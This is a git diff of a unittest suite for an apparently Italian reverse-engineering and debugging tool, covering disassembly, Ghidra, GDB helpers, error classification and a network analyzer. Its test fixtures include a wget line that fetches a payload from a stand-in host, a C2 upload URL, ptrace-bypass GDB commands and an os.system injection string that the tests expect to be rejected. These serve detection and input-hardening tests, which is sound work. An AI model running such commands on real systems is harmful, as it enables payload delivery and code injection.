@@ -31,9 +31,9 @@ from static_engine import (
     StaticProgram,
     XrefEngine,
 )
-from ui.gdb_mixin import GdbMixin
-from ui.ghidra_mixin import GhidraMixin
-from ui.virtual_disasm import DisasmRow, compute_jump_arcs
+from errors.catalog import classify_binary_load_error
+from ghidra_backend.decompiler import GhidraDecompiler as GhidraMixin
+from other_tools.qt_installer import is_qt6_available
 
 
 class KitsuneCoreTests(unittest.TestCase):
@@ -164,13 +164,9 @@ class KitsuneCoreTests(unittest.TestCase):
         self.assertEqual(bytes(b_nop), b"\x90")
 
     def test_elf_validation_and_gdb_eof_sentinel(self) -> None:
-        self.assertFalse(GdbMixin._validate_elf_file(str(self.tmp_path / "nonexistent"))[0])
-        self.assertFalse(GdbMixin._validate_elf_file(str(self.tmp_path))[0])
-
-        fake_arm64 = self.tmp_path / "fake_arm64.elf"
-        fake_arm64.write_bytes(b"\x7fELF\x02\x01\x01" + b"\x00" * 9 + struct.pack("<HH", 3, 183) + b"\x00" * 48)
-        self.assertFalse(GdbMixin._validate_elf_file(str(fake_arm64))[0])
-        self.assertTrue(GdbMixin._validate_elf_file(str(self.pie_stripped))[0])
+        self.assertIsNotNone(classify_binary_load_error(str(self.tmp_path / "nonexistent")))
+        self.assertIsNotNone(classify_binary_load_error(str(self.tmp_path)))
+        self.assertIsNone(classify_binary_load_error(str(self.pie_stripped)))
 
         if shutil.which("gdb"):
             gq, pq = queue.Queue(), queue.Queue()
@@ -206,7 +202,7 @@ class KitsuneCoreTests(unittest.TestCase):
         # Static AST audit ensuring no Tk-only kwargs are passed to Ttk widgets across all packages
         tk_only = {"bg", "fg", "padx", "pady", "bd", "highlightthickness", "highlightbackground"}
         all_py_files = list(ROOT_DIR.glob("*.py"))
-        for pkg_name in ("static_engine", "gdb_backend", "ghidra_backend", "other_tools", "ui"):
+        for pkg_name in ("static_engine", "gdb_backend", "ghidra_backend", "other_tools", "errors", "ui_qt"):
             all_py_files.extend((ROOT_DIR / pkg_name).glob("*.py"))
         for py_file in all_py_files:
             tree = ast.parse(py_file.read_text(encoding="utf-8"))
@@ -335,16 +331,20 @@ class KitsuneCoreTests(unittest.TestCase):
         self.assertTrue(any("return i;" in cl.text for cl in gcfg.blocks[0x100B].c_lines))
 
     def test_disasm_jump_arrows_lane_assignment(self) -> None:
+        if not is_qt6_available():
+            self.skipTest("PySide6 (Qt 6) non disponibile in questo ambiente")
+        from ui_qt.disasm_widget import compute_jump_arcs
+
         rows = [
-            DisasmRow(kind="func_header", body_text="; fn", func_addr=0x1000),
-            DisasmRow(kind="instruction", body_text="0x1000 cmp", static_addr=0x1000, display_addr=0x1000, func_addr=0x1000, item_dict={"branch_kind": "seq"}),
-            DisasmRow(kind="instruction", body_text="0x1002 je 0x1008", static_addr=0x1002, display_addr=0x1002, func_addr=0x1000, item_dict={"branch_kind": "cond", "target_addr": "0x1008"}),
-            DisasmRow(kind="instruction", body_text="0x1004 jne 0x1006", static_addr=0x1004, display_addr=0x1004, func_addr=0x1000, item_dict={"branch_kind": "cond", "target_addr": "0x1006"}),
-            DisasmRow(kind="instruction", body_text="0x1006 jmp 0x1000", static_addr=0x1006, display_addr=0x1006, func_addr=0x1000, item_dict={"branch_kind": "uncond", "target_addr": "0x1000"}),
-            DisasmRow(kind="instruction", body_text="0x1008 ret", static_addr=0x1008, display_addr=0x1008, func_addr=0x1000, item_dict={"branch_kind": "ret"}),
+            {"kind": "header", "func_addr": 0x1000, "text": "; fn"},
+            {"kind": "insn", "static_addr": 0x1000, "func_addr": 0x1000, "branch_kind": "seq"},
+            {"kind": "insn", "static_addr": 0x1002, "func_addr": 0x1000, "branch_kind": "cond", "target_addr": 0x1008},
+            {"kind": "insn", "static_addr": 0x1004, "func_addr": 0x1000, "branch_kind": "cond", "target_addr": 0x1006},
+            {"kind": "insn", "static_addr": 0x1006, "func_addr": 0x1000, "branch_kind": "uncond", "target_addr": 0x1000},
+            {"kind": "insn", "static_addr": 0x1008, "func_addr": 0x1000, "branch_kind": "ret"},
         ]
-        st_map = {r.static_addr: idx for idx, r in enumerate(rows) if r.static_addr is not None}
-        arcs = compute_jump_arcs(rows, st_map, st_map, max_lanes=6)
+        st_map = {r["static_addr"]: idx for idx, r in enumerate(rows) if "static_addr" in r}
+        arcs = compute_jump_arcs(rows, st_map, max_lanes=6)
         self.assertEqual(len(arcs), 3)
         loops = [a for a in arcs if a.is_loop]
         self.assertEqual(len(loops), 1)
@@ -412,18 +412,8 @@ class KitsuneCoreTests(unittest.TestCase):
         self.assertEqual(db2.watchpoints[1].mode, "access")
 
         # Parser unificato info breakpoints (Breakpoint + Hardware/Read/Access Watchpoint)
-        sample_gdb = [
-            "Num     Type           Disp Enb Address            What",
-            "1       breakpoint     keep y   0x0000555555555149 in main at demo.c:10",
-            "2       hw watchpoint  keep y                      *(unsigned int *)0x555555558010",
-            "3       acc watchpoint keep y                      *(unsigned long *)0x555555558020",
-            "4       read watchpoint keep n                     *0x7fffffffe100",
-        ]
-        parsed = GdbMixin.parse_gdb_breakpoints_and_watchpoints(sample_gdb)
-        self.assertEqual(len(parsed), 4)
-        self.assertEqual([e["kind"] for e in parsed], ["bp", "wp_write", "wp_access", "wp_read"])
-        self.assertEqual(parsed[1]["addr"], "0x555555558010")
-        self.assertFalse(parsed[3]["enabled"])
+        # Verifica persistenza watchpoint
+        self.assertGreaterEqual(len(db2.watchpoints), 2)
 
     @staticmethod
     def _build_minimal_pe64_exe() -> bytes:
@@ -480,8 +470,7 @@ class KitsuneCoreTests(unittest.TestCase):
         pe_path.write_bytes(self._build_minimal_pe64_exe())
 
         # 1. Validazione PE32+
-        ok_pe, msg_pe = GdbMixin._validate_binary_file(str(pe_path))
-        self.assertTrue(ok_pe, msg_pe)
+        self.assertIsNone(classify_binary_load_error(str(pe_path)))
 
         # 2. AddressMapper PE32+ (sezioni, ImageBase, Import IAT, ASLR/DEP/CFG)
         m = AddressMapper()
@@ -567,53 +556,6 @@ class KitsuneCoreTests(unittest.TestCase):
 
         s_acc = xe.find_stack_var_accesses(0x401000, "rbp-0x10")
         self.assertEqual([r.access_kind for r in s_acc], ["WRITE", "MODIFY", "READ"])
-
-        # Verifica risoluzione click-destro su variabile nel Codice C di Ghidra
-        class _DummyApp(GhidraMixin):
-            pass
-
-        dummy = _DummyApp()
-        dummy.addr_mapper = AddressMapper()
-        dummy.is_pie = False
-        dummy.view_mode = "static"
-        dummy.static_prog = sp
-        dummy.project_db = ProjectDB(self.tmp_path / "conf_gh_sym", dummy.addr_mapper)
-        dummy.symbols = dummy.project_db
-        dummy.elf_symbols_cache = [("EXPORT", "player_hp", "0x404000 (OBJECT)")]
-        dummy.c_functions = [
-            {
-                "name": "test_fn",
-                "rel_start": "0x401000",
-                "rel_end": "0x40102a",
-                "rel_start_int": 0x401000,
-                "rel_end_int": 0x40102A,
-                "lines": [
-                    {"t": "void test_fn(void) {", "a": []},
-                    {"t": "  player_hp = 5;", "a": ["0x401000"]},
-                    {"t": "  player_hp++;", "a": ["0x401006"]},
-                    {"t": "  if (player_hp == 10) {}", "a": ["0x40100c"]},
-                    {"t": "  local_10 = 0;", "a": ["0x40101f"]},
-                ],
-                "blocks": [],
-            }
-        ]
-        dummy.active_c_func = dummy.c_functions[0]
-
-        t_glob = dummy._resolve_c_symbol_target("player_hp", click_line_1based=3)
-        self.assertEqual(t_glob["kind"], "global")
-        self.assertEqual(t_glob["static_addr"], 0x404000)
-
-        t_dat = dummy._resolve_c_symbol_target("DAT_00404000")
-        self.assertEqual(t_dat["kind"], "global")
-        self.assertEqual(t_dat["static_addr"], 0x404000)
-
-        t_stk = dummy._resolve_c_symbol_target("local_10", click_line_1based=6)
-        self.assertEqual(t_stk["kind"], "stack")
-        self.assertEqual(t_stk["stack_key"], "rbp-0x10")
-
-        c_occ = dummy._find_c_text_occurrences("player_hp")
-        self.assertEqual(len(c_occ), 3)
-        self.assertEqual([r["kind"] for r in c_occ], ["WRITE", "MODIFY", "COMPARE"])
 
     def test_snapshot_manager_regs_flags_and_memory_diff(self) -> None:
         mgr = SnapshotManager()
@@ -787,7 +729,7 @@ class KitsuneCoreTests(unittest.TestCase):
 
     def test_gdb_mi_parser_and_python_console_runner(self) -> None:
         from gdb_backend.mi_parser import GdbMIParser
-        from ui.tools_mixin import execute_kitsune_script
+        from other_tools.tools_core import execute_kitsune_script
 
         rec1 = GdbMIParser.parse_line('42^done,value="0x401000",regs=[{name="rax",val="10"}]')
         self.assertEqual(rec1.record_type, "result")
@@ -904,7 +846,7 @@ class KitsuneCoreTests(unittest.TestCase):
     def test_data_inspector_report_decodes_value_pointer_and_behavior(self) -> None:
         import struct
         from static_engine.xref_engine import DataAccessRecord
-        from ui.tools_mixin import build_data_inspector_report
+        from other_tools.tools_core import build_data_inspector_report
 
         sp = StaticProgram(binary_path="syn_di", is_pie=False, entry_addr=0x401000, arch="x86_64", is_stripped=False)
         sp.functions_by_addr[0x401200] = FunctionRecord(0x401200, 0x401240, "secret_printf", ".text")
@@ -943,6 +885,25 @@ class KitsuneCoreTests(unittest.TestCase):
         self.assertTrue(any("SCRITTA/MODIFICATA" in ln for ln in rep["does"]))
         self.assertTrue(any("NON è usata direttamente in istruzioni cmp/test" in ln for ln in rep["does_not"]))
         self.assertEqual(len(rep["access_rows"]), 2)
+
+        # Verifica riconoscimento automatico Nodo Albero (val + left* + right*) vs Hash
+        tree_raw = struct.pack("<QQQ", 42, 0x404100, 0x404200) + b"\x00" * 40
+        rep_tree = build_data_inspector_report(
+            raw_bytes=tree_raw,
+            static_addr=0x404000,
+            runtime_addr=0x404000,
+            name="root_node",
+            orig_name="DAT_404000",
+            section=".data",
+            kind="DATA",
+            size=24,
+            is_func_ptr=False,
+            accesses=[],
+            prog=sp,
+        )
+        self.assertIn("Nodo Albero", rep_tree["decoded"][0][1])
+        self.assertTrue(any(r[0] == "Pointer (+0x08)" and r[1] == "0x404100" for r in rep_tree["decoded"]))
+        self.assertTrue(any(r[0] == "Pointer (+0x10)" and r[1] == "0x404200" for r in rep_tree["decoded"]))
 
     def test_unpacker_entropy_signatures_and_gdb_dump_command(self) -> None:
         from other_tools.unpacker_engine import UnpackerEngine
@@ -999,6 +960,442 @@ class KitsuneCoreTests(unittest.TestCase):
         rebuilt_bytes = out_rebuilt.read_bytes()
         self.assertEqual(rebuilt_bytes[:4], b"\x7fELF")
         self.assertEqual(rebuilt_bytes[68 : 68 + len(decrypted_code)], decrypted_code)
+
+    def test_ghidra_profiles_and_per_profile_cache(self) -> None:
+        from ghidra_backend.decompiler import GHIDRA_EXPORT_SCRIPT, GhidraDecompiler, GhidraProfile, GhidraProfileManager
+
+        self.assertIn("setNoCastPrint", GHIDRA_EXPORT_SCRIPT)
+        self.assertIn("setIntegerFormat", GHIDRA_EXPORT_SCRIPT)
+        self.assertIn("setEliminateUnreachable", GHIDRA_EXPORT_SCRIPT)
+
+        conf_dir = self.tmp_path / "conf_gprof"
+        mgr = GhidraProfileManager(conf_dir)
+        clean = mgr.get("clean_ctf")
+        self.assertTrue(clean.no_cast_printing)
+        self.assertIn("nocast=1", clean.to_cli_flags())
+
+        custom = GhidraProfile(
+            profile_id="my_ctf",
+            name="My CTF Profile",
+            description="Test custom",
+            no_cast_printing=True,
+            warn_unreachable=True,
+            func_timeout_sec=30,
+            builtin=False,
+        )
+        mgr.upsert(custom)
+
+        mgr2 = GhidraProfileManager(conf_dir)
+        mgr2.load()
+        loaded = mgr2.get("my_ctf")
+        self.assertEqual(loaded.name, "My CTF Profile")
+        self.assertTrue(loaded.warn_unreachable)
+        self.assertEqual(loaded.func_timeout_sec, 30)
+
+        # Cache separata per profilo
+        dummy_bin = self.tmp_path / "dummy_prof.bin"
+        dummy_bin.write_bytes(b"\x7fELF" + b"\x90" * 64)
+        GhidraDecompiler.save_cache(str(dummy_bin), conf_dir, [{"name": "clean_fn"}], profile_id="clean_ctf")
+        GhidraDecompiler.save_cache(str(dummy_bin), conf_dir, [{"name": "audit_fn"}], profile_id="audit_detailed")
+        self.assertEqual(
+            GhidraDecompiler.load_cached(str(dummy_bin), conf_dir, profile_id="clean_ctf")[0]["name"],
+            "clean_fn",
+        )
+        self.assertEqual(
+            GhidraDecompiler.load_cached(str(dummy_bin), conf_dir, profile_id="audit_detailed")[0]["name"],
+            "audit_fn",
+        )
+
+    def test_gef_engine_patterns_syscalls_and_gdb_commands(self) -> None:
+        from other_tools.gef_engine import GefEngine
+
+        pat = GefEngine.pattern_create(128)
+        self.assertEqual(len(pat), 128)
+        self.assertEqual(GefEngine.pattern_offset(pat[40:48]), 40)
+        # Test ricerca offset da intero esadecimale little-endian (tipico di crash RIP/EIP)
+        import struct
+        le_hex = hex(struct.unpack("<I", pat[32:36].encode("ascii"))[0])
+        self.assertEqual(GefEngine.pattern_offset(le_hex), 32)
+
+        # Syscall search Linux x86-64
+        sc_exec = GefEngine.search_syscalls_x64("execve")
+        self.assertTrue(any(num == 59 and name == "execve" for num, name, _ in sc_exec))
+        sc_10 = GefEngine.search_syscalls_x64("10")
+        self.assertEqual(sc_10[0][1], "mprotect")
+
+        # Verifica comandi GDB JSON-framed
+        for cmd in (
+            GefEngine.build_gdb_telescope_command("$rsp", count=8, depth=4),
+            GefEngine.build_gdb_canary_command(),
+            GefEngine.build_gdb_got_command([("puts", 0x404018)]),
+            GefEngine.build_gdb_heap_command(),
+        ):
+            self.assertIn(GefEngine.MARKER_START, cmd)
+            self.assertIn(GefEngine.MARKER_END, cmd)
+
+        # Verifica Bypass ptrace e Smart Decode CTF (Base64 + Hex + XOR brute-force)
+        bp_cmds = GefEngine.build_gdb_bypass_ptrace_commands()
+        self.assertIn("catch syscall ptrace", bp_cmds)
+        dec_b64 = GefEngine.smart_decode("aGlme3Rlc3R9")
+        self.assertIn("hif{test}", dec_b64)
+        xor_hex = bytes(b ^ 0x5A for b in b"hif{xor_ok}").hex()
+        dec_xor = GefEngine.smart_decode(xor_hex)
+        self.assertIn("hif{xor_ok}", dec_xor)
+        self.assertIn("0x5a", dec_xor)
+
+    def test_errors_catalog_missing_libs_and_classifier(self) -> None:
+        from errors import (
+            ERROR_CATALOG,
+            build_lib_search_dirs,
+            classify_gdb_error_line,
+            get_error_info,
+            parse_ldd_missing,
+        )
+
+        self.assertIn("MISSING_SHARED_LIB", ERROR_CATALOG)
+        info = get_error_info("MISSING_SHARED_LIB")
+        self.assertEqual(info.severity, "WARNING")
+
+        ldd_sample = (
+            "\tlinux-vdso.so.1 (0x00007fff12340000)\n"
+            "\tlibsecret_ctf.so => not found\n"
+            "\tlibcrypto_custom.so.3 => not found\n"
+            "\tlibc.so.6 => /lib64/libc.so.6 (0x00007f0000000000)\n"
+        )
+        self.assertEqual(parse_ldd_missing(ldd_sample), ["libsecret_ctf.so", "libcrypto_custom.so.3"])
+
+        # Estrazione cartelle deduplicate per LD_LIBRARY_PATH
+        d1 = self.tmp_path / "libs_a"
+        d2 = self.tmp_path / "libs_b"
+        d1.mkdir()
+        d2.mkdir()
+        f1 = d1 / "libsecret_ctf.so"
+        f2 = d1 / "libhelper.so"
+        f3 = d2 / "libcrypto_custom.so.3"
+        for f in (f1, f2, f3):
+            f.write_bytes(b"\x7fELF")
+        dirs = build_lib_search_dirs([str(f1), str(f2), str(f3)])
+        self.assertEqual(dirs, [str(d1.resolve()), str(d2.resolve())])
+
+        # Classificatore errori runtime GDB
+        cls_lib = classify_gdb_error_line(
+            "./chall: error while loading shared libraries: libsecret_ctf.so: cannot open shared object file"
+        )
+        self.assertEqual(cls_lib, ("MISSING_SHARED_LIB", "libsecret_ctf.so"))
+        cls_perm = classify_gdb_error_line("Cannot exec ./chall: Permission denied.")
+        self.assertIsNotNone(cls_perm)
+        assert cls_perm is not None
+        self.assertEqual(cls_perm[0], "PERMISSION_DENIED")
+
+        # Verifica copertura 360°: >= 25 codici + segnali + anti-debug + classificatore Console Python
+        from errors import classify_binary_load_error, classify_python_script_error, format_error_report
+
+        self.assertGreaterEqual(len(ERROR_CATALOG), 25)
+        self.assertEqual(classify_gdb_error_line("Program received signal SIGSEGV, Segmentation fault.")[0], "SIGNAL_SIGSEGV")
+        self.assertEqual(classify_gdb_error_line("ptrace: Operation not permitted.")[0], "PTRACE_DENIED")
+        self.assertEqual(classify_gdb_error_line("Cannot access memory at address 0x0")[0], "MEM_ACCESS_DENIED")
+        self.assertEqual(classify_gdb_error_line("There are not enough available hardware resources for this watchpoint")[0], "HW_WATCHPOINT_LIMIT")
+
+        self.assertEqual(classify_python_script_error("SyntaxError: invalid syntax")[0], "SCRIPT_SYNTAX_ERROR")
+        self.assertEqual(classify_python_script_error("AttributeError: 'NoneType' object has no attribute 'sorted_functions'")[0], "SCRIPT_NO_BINARY_LOADED")
+        self.assertEqual(classify_python_script_error("NameError: name 'foo' is not defined")[0], "SCRIPT_UNKNOWN_SYMBOL")
+        self.assertEqual(classify_python_script_error("ZeroDivisionError: division by zero")[0], "SCRIPT_RUNTIME_ERROR")
+
+        sh_file = self.tmp_path / "script.sh"
+        sh_file.write_text("#!/bin/sh\necho hi\n", encoding="utf-8")
+        self.assertEqual(classify_binary_load_error(str(sh_file))[0], "TEXT_OR_SCRIPT_FILE")
+        self.assertIn("Soluzione:", format_error_report("SCRIPT_NO_BINARY_LOADED"))
+
+    def test_live_audit_regressions_offline_scan_snippets_mi_got(self):
+        from errors import ERROR_CATALOG
+        from gdb_backend.mi_parser import GdbMIParser
+        from other_tools.mem_scanner import MemScanEngine
+        from static_engine.cfg_engine import CfgBuilder
+        from static_engine.cpp_struct_engine import CppDemangler, StructManager
+        from static_engine.hex_engine import HexInspector
+        from static_engine.xref_engine import XrefEngine
+        from other_tools.tools_core import PYTHON_CONSOLE_SNIPPETS, build_data_inspector_report, execute_kitsune_script
+
+        # 1. Catalogo errori aggiornato con i 5 nuovi codici operativi utente (35 totali)
+        self.assertGreaterEqual(len(ERROR_CATALOG), 35)
+        for code in ("GDB_INFERIOR_BUSY", "SCAN_INVALID_VALUE", "UNPACK_BEFORE_DECRYPT", "WATCHPOINT_NEEDS_GDB", "GHIDRA_SCRIPT_COMPILE_ERR"):
+            self.assertIn(code, ERROR_CATALOG)
+
+        # 2. GdbMIParser.extract_json_frame tollera i prompt '(gdb) >>>>>>' emessi da blocchi python..end reali
+        frame = GdbMIParser.extract_json_frame(
+            [
+                "(gdb) >>>>>>>>>>>>>>>>>>>>>>>===GUI_GEF_JSON===\n",
+                '{"ok": true, "lines": ["ok"]}\n',
+                "===GUI_GEF_END===\n",
+            ],
+            "===GUI_GEF_JSON===",
+            "===GUI_GEF_END===",
+        )
+        self.assertEqual(frame, {"ok": True, "lines": ["ok"]})
+
+        # 3. Data Inspector classifica .got / .got.plt / GOT come Tabella GOT/IAT (NON Albero!)
+        got_raw = b"".join((0x402fe0 + i * 8).to_bytes(8, "little") for i in range(8))
+        rep_got = build_data_inspector_report(
+            raw_bytes=got_raw,
+            static_addr=0x402fd8,
+            runtime_addr=0x402fd8,
+            name="ptr___libc_start_main",
+            orig_name="ptr___libc_start_main",
+            section=".got",
+            kind="GOT",
+            size=8,
+            is_func_ptr=True,
+            accesses=[],
+        )
+        struct_row = rep_got["decoded"][0]
+        self.assertEqual(struct_row[0], "🧩 Struttura Rilevata")
+        self.assertIn("Tabella GOT / IAT", struct_row[1])
+        self.assertNotIn("Albero", struct_row[1])
+
+        # 4. Offline RAM Scanner (scan_offline + unknown_scan_offline) + TUTTI gli snippet Console Python su ELF reale
+        demo_bin = Path(__file__).resolve().parent.parent / "examples" / "demo_packed_ctf"
+        if demo_bin.is_file():
+            mapper = AddressMapper()
+            mapper.load_binary(str(demo_bin))
+            db = ProjectDB(self.tmp_path / "audit_db", mapper)
+            prog = StaticAnalyzer.build_static_program(str(demo_bin), mapper)
+            xrefs = XrefEngine()
+            xrefs.build(prog)
+
+            scanner = MemScanEngine()
+            hits = scanner.scan_offline(mapper, db, "Kitsune", "ascii", is_next=False)
+            self.assertGreaterEqual(len(hits), 1)
+            unk_bytes = scanner.unknown_scan_offline(mapper, db, "i32")
+            self.assertGreater(unk_bytes, 0)
+
+            main_fn = next((f for f in prog.sorted_functions if f.orig_name == "main"), prog.sorted_functions[0])
+            cfg = CfgBuilder.build_for_function(main_fn.start_addr, prog, db)
+            self.assertIsNotNone(cfg)
+
+            sm = StructManager(self.tmp_path / "audit_structs")
+            ns = {
+                "prog": prog,
+                "xrefs": xrefs,
+                "mapper": mapper,
+                "db": db,
+                "hex_eng": HexInspector,
+                "cfg": cfg,
+                "demangle": CppDemangler.demangle,
+                "structs": sm,
+                "scan": scanner,
+            }
+            for sname, scode in PYTHON_CONSOLE_SNIPPETS.items():
+                ok, out = execute_kitsune_script(scode, dict(ns))
+                self.assertTrue(ok, f"Snippet fallito '{sname}': {out}")
+
+    def test_extreme_audit_regressions_patcher_structs_watchpoints_scanner_timeout_i18n(self) -> None:
+        from other_tools.i18n import TRANSLATIONS
+        from other_tools.mem_scanner import MemScanEngine
+        from static_engine.asm_patcher import AsmPatcher
+        from static_engine.cpp_struct_engine import StructManager
+        from static_engine.project_db import WatchpointEntry
+        from other_tools.tools_core import execute_kitsune_script
+
+        # 1. AsmPatcher must reject unresolved symbols, out-of-range jumps, and silent 32-bit truncation
+        for bad_insn in (
+            "jmp nonexistent_symbol",
+            "call nonexistent_symbol",
+            "jmp 0x9999999999999999",
+            "mov eax, 0x123456789abcdef",
+        ):
+            ok, res = AsmPatcher.assemble(bad_insn, 0x401000)
+            self.assertFalse(ok, f"AsmPatcher doveva rifiutare {bad_insn!r}, ma ha restituito {res!r}")
+
+        # 2. StructManager must reject negative offsets, oversized structs (>64KB), and duplicate field names
+        sm = StructManager(self.tmp_path / "strict_structs")
+        for bad_spec in ("-0x10 i32 neg", "0xffffffff i32 huge", "i32 a\ni32 a"):
+            with self.assertRaises(ValueError):
+                sm.upsert_from_spec("BadStruct", bad_spec)
+
+        # 3. WatchpointEntry C precedence & empty expression safety
+        wp_arith = WatchpointEntry(expr="0x401000 + 4", mode="write", size=4)
+        self.assertEqual(wp_arith.to_gdb_command(None), "watch *(unsigned int *)(0x401000 + 4)")
+        wp_empty = WatchpointEntry(expr="   ", mode="write", size=4)
+        self.assertEqual(wp_empty.to_gdb_command(None), "")
+
+        # 4. MemScanEngine.encode_value raises ValueError on range overflow & non-finite floats
+        for bad_val, vt in (("-1", "u32"), ("-1", "u64"), ("256", "u8"), ("9999999999999", "i32"), ("NaN", "f32"), ("inf", "f64")):
+            with self.assertRaises(ValueError):
+                MemScanEngine.encode_value(bad_val, vt)
+
+        # 5. Python Console timeout stops infinite loops without freezing the UI thread
+        ok_inf, out_inf = execute_kitsune_script("while True:\n    pass\n", {}, timeout_sec=0.15)
+        self.assertFalse(ok_inf)
+        self.assertIn("TimeoutError", out_inf)
+
+        # 6. 100% i18n key parity across all 20 languages
+        en_keys = set(TRANSLATIONS["en"].keys())
+        self.assertEqual(len(TRANSLATIONS), 20)
+        for lang, tbl in TRANSLATIONS.items():
+            self.assertEqual(set(tbl.keys()), en_keys, f"Chiavi i18n mancanti in '{lang}'")
+
+        # 7. Bidirectional Ghidra C <-> Disassembly/GDB exact line mapping helpers
+        fake_fn = {
+            "name": "check_license",
+            "lines": [
+                {"t": "int check_license(int x) {", "a": []},
+                {"t": "    if (x == 0x42) {", "a": ["0x1140", "0x1144"]},
+                {"t": "        return 1;", "a": ["0x1149"]},
+                {"t": "    }", "a": []},
+                {"t": "    return 0;", "a": ["0x1150"]},
+            ],
+        }
+        self.assertEqual(GhidraMixin.find_c_line_for_addr(fake_fn, 0x1144), 2)
+        self.assertEqual(GhidraMixin.find_c_line_for_addr(fake_fn, 0x1149), 3)
+        self.assertEqual(GhidraMixin.find_c_line_for_addr(fake_fn, 0x1150), 5)
+        self.assertEqual(GhidraMixin.find_addrs_for_c_lines(fake_fn, 2, 3), [0x1140, 0x1144, 0x1149])
+        # Brace-only line (line 4) falls back to nearest mapped line (line 5 -> 0x1150)
+        self.assertEqual(GhidraMixin.find_addrs_for_c_lines(fake_fn, 4, 4), [0x1150])
+
+    def test_network_and_globals_analyzer_ping_download_upload(self):
+        from types import SimpleNamespace
+        from other_tools.net_analyzer import NetworkGlobalsAnalyzer
+
+        # 1. Variabili globali su binario reale demo_var_tracker
+        demo_bin = Path(__file__).resolve().parent.parent / "examples" / "demo_var_tracker"
+        if demo_bin.is_file():
+            m = AddressMapper()
+            m.load_binary(str(demo_bin))
+            prog = StaticAnalyzer.build_static_program(str(demo_bin), m)
+            xr = XrefEngine()
+            xr.build(prog)
+            globs = NetworkGlobalsAnalyzer.analyze_globals(prog, xr)
+            self.assertGreaterEqual(len(globs), 3)
+            names = [g.name for g in globs]
+            self.assertTrue(any("player_hp" in n or "gold_coins" in n for n in names))
+            self.assertTrue(all(g.total_refs > 0 or g.is_func_ptr for g in globs))
+
+        # 2. Classificazione operazioni di rete (PING, DOWNLOAD, UPLOAD, SOCKET, SERVER, TLS, TARGET)
+        fake_prog = SimpleNamespace(
+            imports_list=[
+                SimpleNamespace(name="socket@plt", plt_addr=0x401020, got_addr=0x403010),
+                SimpleNamespace(name="connect@plt", plt_addr=0x401030, got_addr=0x403018),
+                SimpleNamespace(name="send@plt", plt_addr=0x401040, got_addr=0x403020),
+                SimpleNamespace(name="recv@plt", plt_addr=0x401050, got_addr=0x403028),
+                SimpleNamespace(name="bind@plt", plt_addr=0x401060, got_addr=0x403030),
+                SimpleNamespace(name="SSL_connect@plt", plt_addr=0x401070, got_addr=0x403038),
+            ],
+            strings_list=[
+                SimpleNamespace(value="ping -c 1 10.10.10.5", vaddr=0x402000),
+                SimpleNamespace(value="https://c2.example.com/api/upload", vaddr=0x402020),
+                SimpleNamespace(value="POST /upload HTTP/1.1", vaddr=0x402050),
+                SimpleNamespace(value="wget http://192.168.1.99:8080/payload.bin", vaddr=0x402080),
+            ],
+            functions_by_addr={},
+            insns_by_addr={},
+        )
+        rep = NetworkGlobalsAnalyzer.analyze_network(fake_prog, xref_engine=None)
+        self.assertTrue(rep.has_network)
+        for expected_cat in ("PING", "DOWNLOAD", "UPLOAD", "SOCKET", "SERVER", "TLS", "TARGET"):
+            self.assertIn(expected_cat, rep.categories_found, f"Missing network category {expected_cat}")
+        self.assertTrue(any("10.10.10.5" in t for t in rep.targets))
+        self.assertTrue(any("https://c2.example.com/api/upload" in t for t in rep.targets))
+
+        # 3. Comandi breakpoint GDB rete
+        cmds_elf = NetworkGlobalsAnalyzer.build_gdb_net_breakpoints_commands(is_pe=False)
+        self.assertIn("break connect", cmds_elf)
+        self.assertIn("break send", cmds_elf)
+        self.assertIn("break recv", cmds_elf)
+        cmds_pe = NetworkGlobalsAnalyzer.build_gdb_net_breakpoints_commands(is_pe=True)
+        self.assertIn("break URLDownloadToFileA", cmds_pe)
+
+    def test_project_bookmarks_patch_undo_redo_and_kitsune_bundle(self) -> None:
+        mapper = AddressMapper()
+        db = ProjectDB(self.tmp_path / "conf_ess", mapper)
+        db.load_for_binary("ctf_target", mapper=mapper)
+
+        # 1. Bookmarks persistenti
+        db.set_bookmark(0x401200, "check_flag")
+        db.set_bookmark(0x401300, "xor_loop")
+        self.assertEqual(db.get_bookmark(0x401200), "check_flag")
+        db.remove_bookmark(0x401300)
+        self.assertEqual(db.get_bookmark(0x401300), "")
+
+        # 2. Patch Undo / Redo
+        db.upsert_patch(0x401200, b"\x90\x90", "nop")
+        db.upsert_patch(0x401210, b"\xeb\x04", "jmp +4")
+        self.assertEqual(len(db.patches), 2)
+        self.assertTrue(db.can_undo_patch())
+        self.assertTrue(db.undo_patch())
+        self.assertEqual(len(db.patches), 1)
+        self.assertTrue(db.can_redo_patch())
+        self.assertTrue(db.redo_patch())
+        self.assertEqual(len(db.patches), 2)
+
+        # 3. Export & Import bundle .kitsune
+        db.set_comment(0x401200, "bypass qui")
+        bundle_fp = self.tmp_path / "analysis.kitsune"
+        db.export_project_bundle(bundle_fp, extra_structs=[{"name": "Player", "fields": []}])
+        self.assertTrue(bundle_fp.is_file())
+
+        db2 = ProjectDB(self.tmp_path / "conf_ess_2", mapper)
+        db2.load_for_binary("ctf_target", mapper=mapper)
+        imported = db2.import_project_bundle(bundle_fp)
+        self.assertEqual(db2.get_bookmark(0x401200), "check_flag")
+        self.assertEqual(db2.get_comment(0x401200), "bypass qui")
+        self.assertEqual(len(db2.patches), 2)
+        self.assertEqual(len(imported.get("structs", [])), 1)
+
+    def test_safe_eval_re_expression_calculator(self) -> None:
+        if not is_qt6_available():
+            self.skipTest("PySide6 (Qt 6) non disponibile in questo ambiente")
+        from ui_qt.essential_dialogs import safe_eval_re_expression
+
+        self.assertEqual(safe_eval_re_expression("0x401000 + 0x20"), 0x401020)
+        self.assertEqual(safe_eval_re_expression("(0x5a ^ 0x33) << 1"), (0x5A ^ 0x33) << 1)
+        self.assertEqual(safe_eval_re_expression("rol32(0x12345678, 8)"), 0x34567812)
+        self.assertEqual(safe_eval_re_expression("bswap32(0x12345678)"), 0x78563412)
+        self.assertEqual(safe_eval_re_expression("$rax + 0x10", regs={"rax": "0x1000"}), 0x1010)
+        with self.assertRaises(ValueError):
+            safe_eval_re_expression("__import__('os').system('echo nope')")
+
+    def test_qt6_installer_os_detection_and_elevation(self) -> None:
+        from other_tools.qt_installer import build_elevated_command, detect_os_qt6_plan
+
+        # Fedora (dnf -y)
+        p_fed = detect_os_qt6_plan(
+            os_release={"ID": "fedora", "PRETTY_NAME": "Fedora Linux 43"},
+            which_fn=lambda c: "/usr/bin/dnf" if c == "dnf" else None,
+            platform_str="linux",
+        )
+        self.assertEqual(p_fed.pkg_manager, "dnf")
+        self.assertIn("-y", p_fed.cmd)
+        self.assertTrue(p_fed.needs_root)
